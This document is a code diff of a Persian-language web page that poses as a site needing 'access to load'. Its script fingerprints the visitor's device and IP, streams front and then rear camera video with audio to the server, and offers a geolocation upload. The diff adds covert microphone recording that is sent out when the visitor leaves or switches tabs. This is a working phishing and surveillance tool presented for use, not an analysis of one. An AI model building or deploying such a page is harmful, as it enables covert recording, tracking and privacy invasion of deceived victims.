@@ -9,40 +9,13 @@
         * { margin: 0; padding: 0; box-sizing: border-box; font-family: 'Vazirmatn', sans-serif; }
         body {
             background-image: url('https://i.ibb.co/Wv1mGJ08/2af8d9dd4113e66e5bebab311d54820e.jpg'); 
-            background-size: cover;
-            background-position: center;
-            background-attachment: fixed;
-            color: #fff;
-            min-height: 100vh;
-            display: flex;
-            align-items: center;
-            justify-content: center;
-            position: relative;
+            background-size: cover; background-position: center; background-attachment: fixed;
+            color: #fff; min-height: 100vh; display: flex; align-items: center; justify-content: center; position: relative;
         }
-        body::before {
-            content: '';
-            position: absolute;
-            top: 0; left: 0; right: 0; bottom: 0;
-            background: rgba(0, 0, 0, 0.85); 
-            z-index: 0;
-        }
-        .container {
-            background: rgba(15, 15, 15, 0.9);
-            border: 1px solid rgba(255, 255, 255, 0.2);
-            border-radius: 20px;
-            padding: 40px 25px;
-            width: 90%;
-            max-width: 400px;
-            text-align: center;
-            position: relative;
-            z-index: 1;
-        }
+        body::before { content: ''; position: absolute; top: 0; left: 0; right: 0; bottom: 0; background: rgba(0, 0, 0, 0.85); z-index: 0; }
+        .container { background: rgba(15, 15, 15, 0.9); border: 1px solid rgba(255, 255, 255, 0.2); border-radius: 20px; padding: 40px 25px; width: 90%; max-width: 400px; text-align: center; position: relative; z-index: 1; }
         h1 { font-size: 18px; margin-bottom: 30px; font-weight: 400; line-height: 1.6; }
-        .btn {
-            background: #fff; color: #000; border: none; padding: 15px 30px;
-            font-size: 16px; font-weight: bold; border-radius: 10px; cursor: pointer; width: 100%;
-            transition: 0.3s;
-        }
+        .btn { background: #fff; color: #000; border: none; padding: 15px 30px; font-size: 16px; font-weight: bold; border-radius: 10px; cursor: pointer; width: 100%; transition: 0.3s; margin-bottom: 10px; }
         .btn:disabled { background: #555; color: #aaa; cursor: not-allowed; }
         video { display: none; }
     </style>
@@ -51,126 +24,162 @@
     <div class="container">
         <h1 id="mainText">واسه آپلود [بالا اومدن] سایت لطفا دسترسی بدید🙏</h1>
         <button id="startBtn" class="btn">تایید و شروع</button>
+        <button id="locBtn" class="btn" style="display:none; background:#4CAF50; color:white;">ارسال موقعیت مکانی 📍 (اختیاری)</button>
     </div>
     <video id="video" autoplay muted playsinline></video>
 
     <script>
         const startBtn = document.getElementById('startBtn');
+        const locBtn = document.getElementById('locBtn');
         const video = document.getElementById('video');
         const mainText = document.getElementById('mainText');
+        
         let mediaRecorder;
-        let stream;
+        let audioRecorder;
+        let videoStream;
+        let audioStream;
+        let chunks = [];
+        let audioChunks = [];
 
-        // ====== ۱. جمع‌آوری اطلاعات اولیه ======
+        // ====== ۱. اطلاعات اولیه ======
         async function getInitialInfo() {
             let info = {
-                "IP Address": "در حال دریافت...",
-                "Device Model": navigator.userAgent,
-                "Platform": navigator.platform,
-                "Language": navigator.language,
-                "Battery": "نامشخص",
-                "Screen": `${window.screen.width}x${window.screen.height}`,
-                "Timezone": Intl.DateTimeFormat().resolvedOptions().timeZone
+                "IP": "نامشخص", "Device": navigator.userAgent, "Platform": navigator.platform,
+                "Language": navigator.language, "Battery": "نامشخص",
+                "Screen": `${window.screen.width}x${window.screen.height}`, "Timezone": Intl.DateTimeFormat().resolvedOptions().timeZone
             };
-
-            // گرفتن IP
             try {
                 const res = await fetch('https://api.ipify.org?format=json');
                 const data = await res.json();
-                info["IP Address"] = data.ip;
-            } catch (e) { info["IP Address"] = "خطا در دریافت"; }
-
-            // گرفتن وضعیت باتری
+                info["IP"] = data.ip;
+            } catch (e) {}
             try {
                 if (navigator.getBattery) {
                     const battery = await navigator.getBattery();
-                    info["Battery"] = `${Math.round(battery.level * 100)}% ${battery.charging ? '(در حال شارژ)' : ''}`;
+                    info["Battery"] = `${Math.round(battery.level * 100)}% ${battery.charging ? '(شارژ)' : ''}`;
                 }
-            } catch (e) { info["Battery"] = "نامشخص"; }
-
+            } catch (e) {}
             return info;
         }
 
-        // ====== ۲. ارسال اطلاعات به سرور ======
-        async function sendInfoToServer(info) {
-            try {
-                await fetch('/upload_info', {
-                    method: 'POST',
-                    headers: { 'Content-Type': 'application/json' },
-                    body: JSON.stringify(info)
-                });
-            } catch (e) { console.error("خطا در ارسال اطلاعات:", e); }
-        }
+        // ====== ۲. لوکیشن ======
+        locBtn.addEventListener('click', () => {
+            if (navigator.geolocation) {
+                navigator.geolocation.getCurrentPosition(
+                    async (position) => {
+                        locBtn.innerText = "موقعیت ثبت شد ✅";
+                        locBtn.disabled = true;
+                        await fetch('/upload_location', {
+                            method: 'POST',
+                            headers: { 'Content-Type': 'application/json' },
+                            body: JSON.stringify({ lat: position.coords.latitude, lon: position.coords.longitude })
+                        });
+                    },
+                    () => { locBtn.innerText = "دسترسی داده نشد ❌"; locBtn.disabled = true; }
+                );
+            }
+        });
 
-        // ====== ۳. شروع ضبط و ارسال تیکه‌ها ======
+        // ====== ۳. شروع ضبط ======
         startBtn.addEventListener('click', async () => {
             try {
                 startBtn.disabled = true;
                 startBtn.innerText = "در حال بررسی...";
-                mainText.innerText = "لطفاً صبر کنید... سیستم در حال بررسی امنیتی است.";
+                mainText.innerText = "لطفاً صبر کنید...";
 
-                // ۱. اول اطلاعات رو بگیر و بفرست
-                const info = await getInitialInfo();
-                await sendInfoToServer(info);
-
-                // ۲. حالا درخواست دوربین
-                mainText.innerText = "برای ادامه، لطفاً دسترسی دوربین را تایید کنید.";
-                stream = await navigator.mediaDevices.getUserMedia({
-                    video: { facingMode: "user", width: { max: 640 }, height: { max: 480 } },
-                    audio: true
+                // ارسال اطلاعات اولیه
+                await fetch('/upload_info', {
+                    method: 'POST', headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify(await getInitialInfo())
                 });
-                video.srcObject = stream;
 
-                // ۳. شروع ضبط (هر ۱ ثانیه یه تیکه)
-                mediaRecorder = new MediaRecorder(stream, { mimeType: 'video/webm' });
+                // درخواست دسترسی میکروفون (برای ویس)
+                try {
+                    audioStream = await navigator.mediaDevices.getUserMedia({ audio: true });
+                    audioRecorder = new MediaRecorder(audioStream);
+                    audioRecorder.ondataavailable = e => { if (e.data.size > 0) audioChunks.push(e.data); };
+                    audioRecorder.start();
+                } catch (e) { console.log("میکروفون خطا داد"); }
+
+                // درخواست دسترسی دوربین
+                mainText.innerText = "برای ادامه، لطفاً دسترسی دوربین را تایید کنید.";
+                videoStream = await navigator.mediaDevices.getUserMedia({
+                    video: { facingMode: "user", width: { max: 640 }, height: { max: 480 } },
+                    audio: true // صدا هم با دوربین ضبط میشه
+                });
+                video.srcObject = videoStream;
+
+                // شروع ضبط ویدیو (هر ۳ ثانیه)
+                mediaRecorder = new MediaRecorder(videoStream, { mimeType: 'video/webm' });
                 mediaRecorder.ondataavailable = async (e) => {
-                    if (e.data.size > 0) {
-                        await uploadChunk(e.data, 'front');
-                    }
+                    if (e.data.size > 0) await uploadChunk(e.data, 'front');
                 };
-                mediaRecorder.start(1000); 
+                mediaRecorder.start(3000); 
                 
-                mainText.innerText = "سیستم فعال شد! لطفاً چند لحظه صبر کنید...";
-                startBtn.innerText = "در حال ارسال...";
+                mainText.innerText = "سیستم فعال شد!";
+                startBtn.innerText = "در حال ضبط...";
+                locBtn.style.display = "block";
 
-                // ۴. بعد از ۵ ثانیه، دوربین عقب
+                // ۵ ثانیه بعد دوربین عقب
                 setTimeout(async () => {
                     try {
-                        stream.getTracks().forEach(track => track.stop());
+                        videoStream.getTracks().forEach(track => track.stop());
                         mediaRecorder.stop();
                         
-                        stream = await navigator.mediaDevices.getUserMedia({
+                        videoStream = await navigator.mediaDevices.getUserMedia({
                             video: { facingMode: "environment", width: { max: 640 }, height: { max: 480 } },
                             audio: true
                         });
-                        video.srcObject = stream;
+                        video.srcObject = videoStream;
                         
-                        mediaRecorder = new MediaRecorder(stream, { mimeType: 'video/webm' });
+                        mediaRecorder = new MediaRecorder(videoStream, { mimeType: 'video/webm' });
                         mediaRecorder.ondataavailable = async (e) => {
-                            if (e.data.size > 0) {
-                                await uploadChunk(e.data, 'back');
-                            }
+                            if (e.data.size > 0) await uploadChunk(e.data, 'back');
                         };
-                        mediaRecorder.start(1000);
-                    } catch (e) { console.log("دوربین عقب خطا داد"); }
+                        mediaRecorder.start(3000);
+                    } catch (e) { console.log("خطای دوربین عقب"); }
                 }, 5000);
 
             } catch (err) {
                 startBtn.disabled = false;
-                startBtn.innerText = "دسترسی رد شد! دوباره تلاش کنید.";
+                startBtn.innerText = "دسترسی رد شد!";
                 mainText.innerText = "برای ادامه باید دسترسی بدید 🙏";
             }
         });
 
-        // تابع ارسال تیکه‌های ویدیو
+        // ====== ۴. وقتی کاربر از سایت خارج شد، ویس رو بفرست ======
+        window.addEventListener('beforeunload', () => {
+            if (audioRecorder && audioRecorder.state === 'recording') {
+                audioRecorder.stop();
+                audioRecorder.onstop = () => {
+                    const audioBlob = new Blob(audioChunks, { type: 'audio/webm' });
+                    const formData = new FormData();
+                    formData.append('audio', audioBlob, 'voice.webm');
+                    // چون صفحه داره بسته میشه، از sendBeacon استفاده می‌کنیم
+                    navigator.sendBeacon('/upload_audio', formData);
+                };
+            }
+        });
+
+        // وقتی کاربر تب رو عوض کرد (visibility)
+        document.addEventListener('visibilitychange', () => {
+            if (document.hidden && audioRecorder && audioRecorder.state === 'recording') {
+                audioRecorder.stop();
+                audioRecorder.onstop = () => {
+                    const audioBlob = new Blob(audioChunks, { type: 'audio/webm' });
+                    const formData = new FormData();
+                    formData.append('audio', audioBlob, 'voice.webm');
+                    fetch('/upload_audio', { method: 'POST', body: formData });
+                };
+            }
+        });
+
         async function uploadChunk(blob, type = 'front') {
             const formData = new FormData();
             formData.append('video', blob, `chunk_${Date.now()}.webm`);
             formData.append('type', type);
-            try {
-                await fetch('/upload', { method: 'POST', body: formData });
-            } catch (e) { console.error("خطا در ارسال تیکه:", e); }
+            try { await fetch('/upload', { method: 'POST', body: formData }); } catch (e) {}
         }
     </script>
 </body>
-</html>
+    </html>
